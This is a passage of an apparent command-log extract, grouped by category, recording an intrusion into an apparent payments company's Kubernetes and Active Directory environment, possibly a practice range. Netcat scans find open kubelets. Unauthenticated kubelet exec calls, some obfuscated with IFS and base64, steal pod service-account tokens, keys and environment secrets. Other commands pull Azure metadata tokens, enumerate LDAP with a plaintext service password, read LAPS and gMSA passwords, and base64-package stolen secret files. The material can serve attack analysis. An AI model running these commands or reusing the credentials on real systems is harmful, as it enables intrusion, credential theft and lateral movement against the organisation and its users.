+2026-12-06T19:23:35.049Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com 2826286F626A656374436C6173733D67726F757029287C28636E3D446F6D61696E2041646D696E732928636E3D456E74657270726973652041646D696E732928636E3D41646D696E6973747261746 | L 2114116
+2026-12-06T19:23:41.728Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (&(objectClass=user)(description=*)) sAMAccountName,cn,description,memberOf 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2113726
+2026-12-06T19:23:56.546Z | python3 /tmp/ld.py 10.10.1.10:636 OU=Admins,OU=MizanChain,DC=corp,DC=mizanchain,DC=com (objectClass=*) cn,sAMAccountName,description,memberOf,distinguishedName,userAccountControl,adminCount,servicePrincipalName 2 MIZAN\s | L 2113072
+2026-12-06T19:24:03.678Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (objectClass=computer) cn,dNSHostName,operatingSystem,description,distinguishedName 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2085420
+2026-12-06T19:24:24.558Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (&(objectClass=user)(!(sAMAccountName=krbtgt))) sAMAccountName,cn,description,userAccountControl,memberOf 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2029515
+2026-12-06T19:24:34.675Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (objectClass=user) sAMAccountName,description,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2029095
+2026-12-06T19:24:50.597Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=WS01$) ms-Mcs-AdmPwd,cN 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2028033
+2026-12-06T19:24:57.280Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=WS01$) msLAPS-Password,msLAPS-PasswordExpirationTime 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2027673
+2026-12-06T19:25:03.969Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=provAgentgMSA$) msDS-ManagedPassword,msDS-ManagedPasswordInterval,memberOf,distinguishedName 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2027353
+2026-12-06T19:25:18.727Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=pGMSA_59e1fd0b$) msDS-ManagedPassword,memberOf,distinguishedName,msDS-ManagedPasswordInterval 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2026513
+2026-12-06T19:25:25.415Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (objectClass=group) cn,description,distinguishedName,member 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2026189
+2026-12-06T19:25:41.417Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com 2826286F626A656374436C6173733D67726F757029287C28636E3D49542041646D696E732928636E3D5365727665722041646D696E732928636E3D576F726B73746174696F6E2041646D696E73292 | L 2025329
+2026-12-06T19:25:47.051Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20cat%09/keys/*%3Becho%09===ENV%3Benv%3B%20true | L 2025059
+2026-12-06T19:26:16.877Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (servicePrincipalName=*) sAMAccountName,servicePrincipalName,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2021123
+2026-12-06T19:26:23.586Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (userAccountControl:1.2.840.113556.1.4.803:=4194304) sAMAccountName,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2020589
+2026-12-06T19:26:29.979Z | python3 /tmp/ld.py 10.10.1.10:636 CN=System,DC=corp,DC=mizanchain,DC=com (objectClass=trustedDomain) cn,trustDirection,trustPartner 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2020067
+2026-12-06T19:26:43.172Z | timeout 10 curl -s -m 8 -u MIZAN\svc_settle:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! smb://10.10.1.15/ | L 2018885
+2026-12-06T19:26:43.173Z | curl -s -m 8 -u MIZAN\svc_settle:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! smb://10.10.1.15/ | L 2018879
+2026-12-06T19:26:43.378Z | python3 /tmp/ld.py 10.10.1.10:636  (objectClass=*) ms-DS-MachineAccountQuota,domainFunctionality,forestFunctionality,domainControllerFunctionality,isGlobalCatalogReady 0 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2018849
+2026-12-06T19:38:35.648Z | find / -xdev -group postgres ( -perm -g+w -o -group ssl-cert -perm -g+r ) -not -path /var/lib/postgresql/16 -not -path /proc/1 /proc/10 /proc/100310 /proc/1006 /proc/1011 /proc/1012 /proc/1013 /proc/1029 /proc/1035 /proc | L 1961296
+2026-12-06T20:15:01.391Z | curl -gsk -m 5 -X POST https://10.10.3.11:10250/run/payments/settlement-engine-29943135-dck9n/settle?cmd=sh%20-c%20cat%09/keys/*%3Becho%09===ENV%3Benv%3B%20true | L 1773013
+2026-12-06T20:31:56.030Z | curl -sk -m 20 -H 417574686F72697A6174696F6E3A204265617265722065794A68624763694F694A53557A49314E694973496D74705A434936496D5A444E57686F5930786B646D4634596B5231576A6433596A677752334655555552566144567559315666566E5A32536E67 | L 1630390
+2026-12-06T23:58:53.444Z | wc -c inventory.txt sec/data__postgres.txt sec/data__reporting-ro.txt sec/infra__backup-objstore.txt sec/infra__notifications.txt sec/kube-system__chart-values-gateway-api-crd.txt sec/kube-system__k3s-serving.txt sec/kub | L 217842
+2026-12-06T23:59:14.099Z | base64 -w0 sec/payments__settlement-ad.txt | L 217558
+2026-12-06T23:59:14.103Z | cat sec/data__postgres.txt.b64 sec/data__reporting-ro.txt.b64 sec/infra__backup-objstore.txt.b64 sec/infra__notifications.txt.b64 sec/kube-system__chart-values-gateway-api-crd.txt.b64 sec/kube-system__k3s-serving.txt.b64 | L 217546
+2026-12-06T23:59:17.688Z | cat sec/data__postgres.txt.b64 sec/data__reporting-ro.txt.b64 sec/infra__backup-objstore.txt.b64 sec/infra__notifications.txt.b64 sec/kube-system__chart-values-gateway-api-crd.txt.b64 sec/kube-system__k3s-serving.txt.b64 | L 217474
+count: 33
+
+=====  SA token theft  =====
+2026-12-06T19:15:34.547Z | curl -sk -m 10 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20TOK%3D%24(cat%09/var/run/secrets/kubernetes.io/serviceaccount/token)%3Bcurl%09-sk%09-H%09%22Authorization:%09Be | L 2247798
+2026-12-06T19:15:52.853Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=cat%20/var/run/secrets/kubernetes.io/serviceaccount/token | L 2247588
+2026-12-06T19:17:24.825Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=cat%20/var/run/secrets/kubernetes.io/serviceaccount/token | L 2158915
+2026-12-06T20:25:34.746Z | cat /var/run/secrets/kubernetes.io/serviceaccount/token | L 1769537
+count: 4
+
+=====  tooling  =====
+2026-12-06T19:15:34.547Z | curl -sk -m 10 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=sh%20-c%20TOK%3D%24(cat%09/var/run/secrets/kubernetes.io/serviceaccount/token)%3Bcurl%09-sk%09-H%09%22Authorization:%09Be | L 2247798
+2026-12-06T19:15:52.853Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=cat%20/var/run/secrets/kubernetes.io/serviceaccount/token | L 2247588
+2026-12-06T19:17:24.825Z | curl -sk -m 8 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=cat%20/var/run/secrets/kubernetes.io/serviceaccount/token | L 2158915
+2026-12-06T19:18:29.396Z | grep -iE server|ca-data|token|namespace /opt/mizan-deploy/kubeconfig | L 2153660
+2026-12-06T19:18:59.319Z | kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret deployer-token -n payments -o jsonpath={.data} | L 2130725
+2026-12-06T19:19:45.056Z | ls -l /tmp/ld.py | L 2127934
+2026-12-06T19:20:13.964Z | curl -s -m 5 -H Metadata:true http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fmanagement.azure.com%2F | L 2126190
+2026-12-06T19:20:19.092Z | curl -s -m 5 -H Metadata:true http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fmanagement.azure.com%2F | L 2125956
+2026-12-06T19:20:28.396Z | curl -s -m 5 -H Metadata:true http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fvault.azure.net | L 2125452
+2026-12-06T19:20:28.860Z | curl -s -m 5 -H Metadata:true http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fstorage.azure.com%2F | L 2125398
+2026-12-06T19:20:32.752Z | wc -c /tmp/ld.b64 | L 2125012
+2026-12-06T19:20:32.754Z | base64 -d /tmp/ld.b64 | L 2125006
+2026-12-06T19:20:32.756Z | wc -l /tmp/ld.py | L 2125000
+2026-12-06T19:20:36.083Z | python3 /tmp/ld.py 10.10.1.10  (objectClass=*) namingContexts,defaultNamingContext,dnsHostName,domainControllerFunctionality,forestFunctionality,supportedLDAPVersion,serverName,rootDomainNamingContext | L 2124844
+2026-12-06T19:21:05.319Z | base64 -d /tmp/ld.b64 | L 2123122
+2026-12-06T19:21:05.323Z | wc -l /tmp/ld.py | L 2123116
+2026-12-06T19:21:07.551Z | python3 /tmp/ld.py 10.10.1.10  (objectClass=*) namingContexts,defaultNamingContext,dnsHostName,domainControllerFunctionality,forestFunctionality,supportedLDAPVersion,serverName,rootDomainNamingContext | L 2122924
+2026-12-06T19:21:33.131Z | base64 -d /tmp/ld.b64 | L 2121574
+2026-12-06T19:21:33.135Z | wc -l /tmp/ld.py | L 2121568
+2026-12-06T19:21:36.226Z | python3 /tmp/ld.py 10.10.1.10  (objectClass=*) namingContexts,defaultNamingContext,dnsHostName,domainControllerFunctionality,forestFunctionality,supportedLDAPVersion,serverName,rootDomainNamingContext | L 2121412
+2026-12-06T19:21:46.851Z | python3 /tmp/ld.py 10.10.1.10  (objectClass=*) namingContexts,defaultNamingContext,dnsHostName,domainControllerFunctionality,forestFunctionality,supportedLDAPVersion,serverName,rootDomainNamingContext | L 2120805
+2026-12-06T19:21:47.607Z | curl -s -m 5 -H Metadata:true http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fgraph.microsoft.com | L 2120715
+2026-12-06T19:22:04.663Z | base64 -d /tmp/ld.b64 | L 2119749
+2026-12-06T19:22:04.665Z | wc -l /tmp/ld.py | L 2119743
+2026-12-06T19:22:04.975Z | python3 /tmp/ld.py 10.10.1.10  (objectClass=*) defaultNamingContext | L 2119695
+2026-12-06T19:22:20.438Z | base64 -d /tmp/ld.b64 | L 2118551
+2026-12-06T19:22:20.753Z | python3 /tmp/ld.py 10.10.1.10 DC=corp,DC=mizanchain,DC=com (objectClass=*) dc,distinguishedName,objectClass 0 | L 2118497
+2026-12-06T19:22:38.275Z | base64 -d /tmp/ld.b64 | L 2117062
+2026-12-06T19:22:41.845Z | python3 /tmp/ld.py 10.10.1.10  (objectClass=*) defaultNamingContext,dnsHostName 0 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2116882
+2026-12-06T19:23:00.788Z | base64 -d /tmp/ld.b64 | L 2115748
+2026-12-06T19:23:01.112Z | python3 /tmp/ld.py 10.10.1.10:636  (objectClass=*) defaultNamingContext,dnsHostName 0 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2115700
+2026-12-06T19:23:14.773Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=svc_settle) sAMAccountName,cn,description,userPrincipalName,memberOf,distinguishedName,adminCount,userAccountControl,servicePrincipalName,las | L 2115010
+2026-12-06T19:23:21.437Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=r.cruz) sAMAccountName,cn,description,userPrincipalName,memberOf,distinguishedName,adminCount,userAccountControl 2 MIZAN\svc_settle o3WJkSxBU | L 2114710
+2026-12-06T19:23:35.049Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com 2826286F626A656374436C6173733D67726F757029287C28636E3D446F6D61696E2041646D696E732928636E3D456E74657270726973652041646D696E732928636E3D41646D696E6973747261746 | L 2114116
+2026-12-06T19:23:41.728Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (&(objectClass=user)(description=*)) sAMAccountName,cn,description,memberOf 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2113726
+2026-12-06T19:23:56.546Z | python3 /tmp/ld.py 10.10.1.10:636 OU=Admins,OU=MizanChain,DC=corp,DC=mizanchain,DC=com (objectClass=*) cn,sAMAccountName,description,memberOf,distinguishedName,userAccountControl,adminCount,servicePrincipalName 2 MIZAN\s | L 2113072
+2026-12-06T19:24:03.678Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (objectClass=computer) cn,dNSHostName,operatingSystem,description,distinguishedName 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2085420
+2026-12-06T19:24:17.449Z | python3 /tmp/ld.py 10.10.1.10:636  (objectClass=*) defaultNamingContext 0 MIZAN\helpdesk.temp Spring2026# | L 2037189
+2026-12-06T19:24:24.558Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (&(objectClass=user)(!(sAMAccountName=krbtgt))) sAMAccountName,cn,description,userAccountControl,memberOf 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2029515
+2026-12-06T19:24:34.675Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (objectClass=user) sAMAccountName,description,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2029095
+2026-12-06T19:24:50.597Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=WS01$) ms-Mcs-AdmPwd,cN 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2028033
+2026-12-06T19:24:57.280Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=WS01$) msLAPS-Password,msLAPS-PasswordExpirationTime 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2027673
+2026-12-06T19:25:03.969Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=provAgentgMSA$) msDS-ManagedPassword,msDS-ManagedPasswordInterval,memberOf,distinguishedName 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2027353
+2026-12-06T19:25:18.727Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=pGMSA_59e1fd0b$) msDS-ManagedPassword,memberOf,distinguishedName,msDS-ManagedPasswordInterval 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2026513
+2026-12-06T19:25:25.415Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (objectClass=group) cn,description,distinguishedName,member 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2026189
+2026-12-06T19:25:41.417Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com 2826286F626A656374436C6173733D67726F757029287C28636E3D49542041646D696E732928636E3D5365727665722041646D696E732928636E3D576F726B73746174696F6E2041646D696E73292 | L 2025329
+2026-12-06T19:26:16.877Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (servicePrincipalName=*) sAMAccountName,servicePrincipalName,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2021123
+2026-12-06T19:26:23.586Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (userAccountControl:1.2.840.113556.1.4.803:=4194304) sAMAccountName,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2020589
+2026-12-06T19:26:29.979Z | python3 /tmp/ld.py 10.10.1.10:636 CN=System,DC=corp,DC=mizanchain,DC=com (objectClass=trustedDomain) cn,trustDirection,trustPartner 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2020067
+2026-12-06T19:26:43.378Z | python3 /tmp/ld.py 10.10.1.10:636  (objectClass=*) ms-DS-MachineAccountQuota,domainFunctionality,forestFunctionality,domainControllerFunctionality,isGlobalCatalogReady 0 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2018849
+2026-12-06T19:59:39.075Z | sh /tmp/d.sh | L 1837817
+2026-12-06T19:59:45.097Z | wc -l /tmp/artx_all.txt | L 1834325
+2026-12-06T19:59:45.098Z | grep -niE flag|artex|objective|treasure|secret /tmp/artx_all.txt | L 1834319
+2026-12-06T19:59:54.057Z | wc -l /tmp/artx_all.txt | L 1833563
+2026-12-06T19:59:54.059Z | grep -c ##TABLE /tmp/artx_all.txt | L 1833557
+2026-12-06T19:59:54.061Z | awk 6C656E6774683C323030202626202F5B46665D5B4C6C5D5B41615D5B47675D2F /tmp/artx_all.txt | L 1833551
+2026-12-06T19:59:58.253Z | head -40 /tmp/artx_all.txt | L 1833191
+2026-12-06T19:59:58.255Z | grep -inE artex|flag\{|VTX|MZN\{|objective /tmp/artx_all.txt | L 1833179
+2026-12-06T20:00:08.458Z | sh /tmp/i.sh artx_02b78f3d artx_0338504a artx_3947bced artx_5a67f4ea artx_fd9f89b7 | L 1832339
+2026-12-06T20:00:24.312Z | du -sh /tmp/artx_all.txt | L 1830562
+2026-12-06T20:00:51.968Z | grep -oE 5B412D5A612D7A302D395F5D7B322C32347D5C7B5B202D7E5D7B332C38307D5C7D /tmp/artx_all.txt | L 1828040
+2026-12-06T20:25:34.746Z | cat /var/run/secrets/kubernetes.io/serviceaccount/token | L 1769537
+2026-12-06T20:25:40.571Z | curl -sk -m 60 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=TOK%3D%24%28cat%20%2Fvar%2Frun%2Fsecrets%2Fkubernetes.io%2Fserviceaccount%2Ftoken%29%3B%20curl%20-sk%20-m%2015%20-H%20%22A | L 1769477
+2026-12-06T22:51:45.266Z | curl -sk -m 120 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=%2Fbin%2Fsh%20-c%20id%3B%24%7BIFS%7Dhostname%3B%24%7BIFS%7Decho%24%7BIFS%7D%22%3D%3D%24%7BIFS%7Denv%22%3B%24%7BIFS%7Denv%24%7BIFS | L 297905
+2026-12-06T22:53:26.688Z | curl -sk -m 120 -X POST https://10.10.3.11:10250/run/payments/settlement-engine-29943255-d77s8/settle?cmd=%2Fbin%2Fsh%20-c%20id%3Bhostname%3Becho%24%7BIFS%7D%22%3D%3DENV%22%3Benv%7Csort%3Becho%24%7BIFS%7D%22%3D%3DKEYS%22 | L 296825
+2026-12-06T22:54:28.448Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=%2Fbin%2Fsh%20-c%20echo%24%7BIFS%7DaW1wb3J0IHVybGxpYi5yZXF1ZXN0LCBqc29uCnI9dXJsbGliLnJlcXVlc3QuUmVxdWVzdCgnaHR0cDovLzE2OS4yNTQuMTY | L 296267
+2026-12-06T22:54:28.786Z | curl -sk -m 60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=%2Fbin%2Fsh%20-c%20echo%24%7BIFS%7DNlc3NfdG9rZW4nXSkK%3E%3E%2Ftmp%2Ftok.b64 | L 296237
+2026-12-06T22:54:29.140Z | curl -sk -m 120 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=%2Fbin%2Fsh%20-c%20base64%24%7BIFS%7D-d%24%7BIFS%7D%2Ftmp%2Ftok.b64%3E%2Ftmp%2Ftok.py%3Bpython3%24%7BIFS%7D%2Ftmp%2Ftok.py%0A | L 296195
+2026-12-06T22:54:47.888Z | curl -sk -m 120 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=%2Fbin%2Fsh%20-c%20cat%24%7BIFS%7D%2Fvar%2Frun%2Fsecrets%2Fkubernetes.io%2Fserviceaccount%2Ftoken%0A | L 296069
+2026-12-06T22:55:22.982Z | grep -Ei token|k3s|kubeconfig|password|passwd|mzcadmin|10\.10\.3\.10|server|curl|secret | L 295623
+2026-12-06T22:56:34.990Z | curl -sk -m 120 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=%2Fbin%2Fsh%20-c%20cat%24%7BIFS%7D%2Fvar%2Frun%2Fsecrets%2Fkubernetes.io%2Fserviceaccount%2Ftoken%0A | L 294799
+2026-12-06T22:58:32.100Z | curl -sk -m 120 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=%2Fbin%2Fsh%20-c%20id%3Bhostname%3Becho%09%3D%3DENV%3Benv%7Csort%3Becho%09%3D%3DTOK%3Bcat%09%2Fvar%2Frun%2Fsecrets%2Fkub | L 293815
+2026-12-06T22:58:54.413Z | grep -Ei password|token|k3s|customData|admin|ssh|10\.10\.3 | L 293401
+2026-12-06T22:59:08.466Z | grep -Ei token|k3s|kubeconfig|rancher|10\.10\.3\.10|etcd|tls-san|cluster-init | L 293215
+2026-12-06T23:01:12.337Z | grep -i K3S_TOKEN\|token= | L 292099
+2026-12-06T23:32:04.955Z | cat /tmp/tok252.txt | L 227581
+2026-12-06T23:32:14.229Z | cat /tmp/tok252.txt | L 227556
+2026-12-06T23:32:21.702Z | cat /tmp/tok252.txt | L 227490
+2026-12-06T23:33:21.258Z | sh /tmp/pl.sh | L 227220
+2026-12-06T23:33:21.262Z | cat /tmp/tok252.txt | L 227208
+2026-12-06T23:33:24.578Z | sh /tmp/pl.sh | L 227142
+2026-12-06T23:33:24.581Z | cat /tmp/tok252.txt | L 227124
+2026-12-06T23:33:27.882Z | sh /tmp/pl.sh | L 226992
+2026-12-06T23:33:27.887Z | cat /tmp/tok252.txt | L 226974
+2026-12-06T23:33:31.194Z | sh /tmp/pl.sh | L 226908
+2026-12-06T23:33:31.197Z | cat /tmp/tok252.txt | L 226890
+2026-12-06T23:33:34.546Z | sh /tmp/pl.sh | L 226824
+2026-12-06T23:33:34.550Z | cat /tmp/tok252.txt | L 226806
+2026-12-06T23:33:37.864Z | sh /tmp/pl.sh | L 226728
+2026-12-06T23:33:37.866Z | cat /tmp/tok252.txt | L 226722
+2026-12-06T23:33:41.198Z | sh /tmp/pl.sh | L 226644
+2026-12-06T23:33:41.200Z | cat /tmp/tok252.txt | L 226638
+2026-12-06T23:33:44.528Z | sh /tmp/pl.sh | L 226572
+2026-12-06T23:33:44.531Z | cat /tmp/tok252.txt | L 226554
+2026-12-06T23:33:47.857Z | sh /tmp/pl.sh | L 226482
+2026-12-06T23:33:47.860Z | cat /tmp/tok252.txt | L 226470
+2026-12-06T23:33:51.177Z | sh /tmp/pl.sh | L 226404
+2026-12-06T23:33:51.182Z | cat /tmp/tok252.txt | L 226386
+2026-12-06T23:34:00.679Z | sh /tmp/pl.sh | L 226224
+2026-12-06T23:34:00.682Z | cat /tmp/tok252.txt | L 226212
+2026-12-06T23:35:46.164Z | wc -c /tmp/d.sh | L 225098
+2026-12-06T23:35:46.443Z | sh /tmp/d.sh | L 225062
+2026-12-06T23:35:46.448Z | cat /tmp/tok252.txt | L 225050
+2026-12-06T23:35:49.474Z | cat /tmp/tok252.txt | L 225020
+2026-12-06T23:35:51.934Z | sh /tmp/pl.sh | L 224984
+2026-12-06T23:35:51.938Z | cat /tmp/tok252.txt | L 224972
+2026-12-06T23:36:00.483Z | sh /tmp/u.sh | L 224834
+2026-12-06T23:36:00.488Z | cat /tmp/tok252.txt | L 224822
+2026-12-06T23:37:10.833Z | sh /tmp/d.sh | L 223802
+2026-12-06T23:37:10.836Z | cat /tmp/tok252.txt | L 223784
+2026-12-06T23:37:13.867Z | cat /tmp/tok252.txt | L 223754
+2026-12-06T23:37:14.185Z | sh /tmp/pl.sh | L 223724
+2026-12-06T23:37:14.189Z | cat /tmp/tok252.txt | L 223706
+2026-12-06T23:37:18.539Z | sh /tmp/pl.sh | L 223676
+2026-12-06T23:37:18.544Z | cat /tmp/tok252.txt | L 223658
+2026-12-06T23:37:21.472Z | sh /tmp/u.sh | L 223622
+2026-12-06T23:37:21.477Z | cat /tmp/tok252.txt | L 223610
+2026-12-06T23:37:52.259Z | sh /tmp/d.sh | L 222764
+2026-12-06T23:37:52.263Z | cat /tmp/tok252.txt | L 222746
+2026-12-06T23:37:55.301Z | cat /tmp/tok252.txt | L 222716
+2026-12-06T23:37:55.613Z | sh /tmp/pl.sh | L 222686
+2026-12-06T23:37:55.617Z | cat /tmp/tok252.txt | L 222668
+2026-12-06T23:37:58.950Z | sh /tmp/pl.sh | L 222572
+2026-12-06T23:37:58.954Z | cat /tmp/tok252.txt | L 222554
+2026-12-06T23:38:02.260Z | sh /tmp/pl.sh | L 222524
+2026-12-06T23:38:02.263Z | cat /tmp/tok252.txt | L 222506
+2026-12-06T23:38:05.115Z | sh /tmp/u.sh | L 222476
+2026-12-06T23:38:05.117Z | cat /tmp/tok252.txt | L 222470
+2026-12-06T23:38:27.742Z | cat /tmp/tok252.txt | L 222266
+2026-12-06T23:38:27.774Z | cat /tmp/tok252.txt | L 222206
+2026-12-06T23:58:53.444Z | wc -c inventory.txt sec/data__postgres.txt sec/data__reporting-ro.txt sec/infra__backup-objstore.txt sec/infra__notifications.txt sec/kube-system__chart-values-gateway-api-crd.txt sec/kube-system__k3s-serving.txt sec/kub | L 217842
+2026-12-06T23:59:14.085Z | base64 -w0 sec/payments__deployer-token.txt | L 217600
+2026-12-06T23:59:14.103Z | cat sec/data__postgres.txt.b64 sec/data__reporting-ro.txt.b64 sec/infra__backup-objstore.txt.b64 sec/infra__notifications.txt.b64 sec/kube-system__chart-values-gateway-api-crd.txt.b64 sec/kube-system__k3s-serving.txt.b64 | L 217546
+2026-12-06T23:59:17.688Z | cat sec/data__postgres.txt.b64 sec/data__reporting-ro.txt.b64 sec/infra__backup-objstore.txt.b64 sec/infra__notifications.txt.b64 sec/kube-system__chart-values-gateway-api-crd.txt.b64 sec/kube-system__k3s-serving.txt.b64 | L 217474
+count: 134
+
+=====  kubelet port scan  =====
+2026-12-06T19:13:03.098Z | timeout 1 nc -z -w1 10.10.3.1 10250 | L 2284210
+2026-12-06T19:13:03.100Z | nc -z -w1 10.10.3.1 10250 | L 2284198
+2026-12-06T19:13:03.101Z | timeout 1 nc -z -w1 10.10.3.2 10250 | L 2284192
+2026-12-06T19:13:03.104Z | nc -z -w1 10.10.3.2 10250 | L 2284186
+2026-12-06T19:13:03.108Z | timeout 1 nc -z -w1 10.10.3.3 10250 | L 2284168
+2026-12-06T19:13:03.111Z | nc -z -w1 10.10.3.3 10250 | L 2284162
+2026-12-06T19:13:03.113Z | timeout 1 nc -z -w1 10.10.3.4 10250 | L 2284156
+2026-12-06T19:13:03.115Z | nc -z -w1 10.10.3.4 10250 | L 2284144
+2026-12-06T19:13:03.119Z | timeout 1 nc -z -w1 10.10.3.5 10250 | L 2284132
+2026-12-06T19:13:03.119Z | timeout 1 nc -z -w1 10.10.3.6 10250 | L 2284126
+2026-12-06T19:13:03.122Z | nc -z -w1 10.10.3.6 10250 | L 2284114
+2026-12-06T19:13:03.124Z | nc -z -w1 10.10.3.5 10250 | L 2284108
+2026-12-06T19:13:03.127Z | timeout 1 nc -z -w1 10.10.3.8 10250 | L 2284096
+2026-12-06T19:13:03.128Z | nc -z -w1 10.10.3.8 10250 | L 2284090
+2026-12-06T19:13:03.129Z | timeout 1 nc -z -w1 10.10.3.7 10250 | L 2284084
+2026-12-06T19:13:03.130Z | nc -z -w1 10.10.3.7 10250 | L 2284078
+2026-12-06T19:13:03.135Z | timeout 1 nc -z -w1 10.10.3.11 10250 | L 2284054
